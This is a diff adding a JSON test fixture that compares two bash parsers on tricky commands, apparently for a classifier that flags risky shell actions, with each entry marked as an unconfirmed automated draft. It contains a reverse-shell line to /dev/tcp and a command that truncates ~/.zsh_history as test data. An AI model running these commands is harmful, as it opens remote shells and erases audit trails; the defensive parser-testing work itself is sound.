@@ -1,0 +1,126 @@
+[
+  {
+    "command": "time make build",
+    "unbash": {
+      "ok": true,
+      "commands": [
+        [
+          "make",
+          "build"
+        ]
+      ]
+    },
+    "treeSitter": {
+      "ok": true,
+      "commands": [
+        [
+          "time",
+          "make",
+          "build"
+        ]
+      ]
+    },
+    "reviewer": "automated draft, not yet confirmed by a person",
+    "reason": "In bash `time` is a reserved word that times the whole pipeline. unbash parses it as the keyword and leaves `make build` as the command; tree-sitter-bash 0.25.1 parses `time` as a command name. unbash matches bash. Either way `make build` is the command that runs, and unwraps the command forms (`command time`, `/usr/bin/time`)."
+  },
+  {
+    "command": "coproc cat",
+    "unbash": {
+      "ok": true,
+      "commands": [
+        [
+          "cat"
+        ]
+      ]
+    },
+    "treeSitter": {
+      "ok": true,
+      "commands": [
+        [
+          "coproc",
+          "cat"
+        ]
+      ]
+    },
+    "reviewer": "automated draft, not yet confirmed by a person",
+    "reason": "tree-sitter-bash 0.25.1 has no `coproc` rule and parses `coproc` as a command name. unbash parses the keyword and segments its body (`cat`, in the background). unbash matches bash."
+  },
+  {
+    "command": "echo `echo \\`id\\``",
+    "unbash": {
+      "ok": true,
+      "commands": [
+        [
+          "echo",
+          "`echo \\`id\\``"
+        ],
+        [
+          "echo",
+          "`id`"
+        ],
+        [
+          "id"
+        ]
+      ]
+    },
+    "treeSitter": {
+      "ok": true,
+      "commands": [
+        [
+          "echo",
+          "`echo \\`id\\``"
+        ],
+        [
+          "echo",
+          "`id`"
+        ]
+      ]
+    },
+    "reviewer": "automated draft, not yet confirmed by a person",
+    "reason": "Inside backticks, an escaped backtick opens a nested substitution, so bash runs `id`. unbash decodes the escapes and segments the innermost `id`; tree-sitter-bash 0.25.1 keeps `` `id` `` as a plain word of the inner echo and misses that command. unbash matches bash, and it is the stricter of the two."
+  },
+  {
+    "command": "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1",
+    "unbash": {
+      "ok": true,
+      "commands": [
+        [
+          "bash",
+          "-i",
+          ">&/dev/tcp/10.0.0.1/4444",
+          "0>&1"
+        ]
+      ]
+    },
+    "treeSitter": {
+      "ok": true,
+      "commands": [
+        [
+          "bash",
+          "-i",
+          ">&/dev/tcp/10.0.0.1/44440",
+          ">&1"
+        ]
+      ]
+    },
+    "reviewer": "automated draft, not yet confirmed by a person",
+    "reason": "In bash, ` 0>&1` after the target is a second redirect (descriptor 0 onto 1). tree-sitter-bash 0.25.1 joins the descriptor number to the previous redirect target. unbash matches bash; either way the target is `/dev/tcp/…`, which the paths classify as `network.tunnel`."
+  },
+  {
+    "command": "> ~/.zsh_history",
+    "unbash": {
+      "ok": true,
+      "commands": [
+        [
+          ">~/.zsh_history"
+        ]
+      ]
+    },
+    "treeSitter": {
+      "ok": true,
+      "commands": []
+    },
+    "reviewer": "automated draft, not yet confirmed by a person",
+    "reason": "A redirect with no command still truncates the file. unbash keeps it as a command with only a redirect; tree-sitter-bash 0.25.1 has no command node for it, so the projection is empty. the paths read the redirect from unbash's parse, so the truncation is classified (`history.wipe`)."
+  }
+]
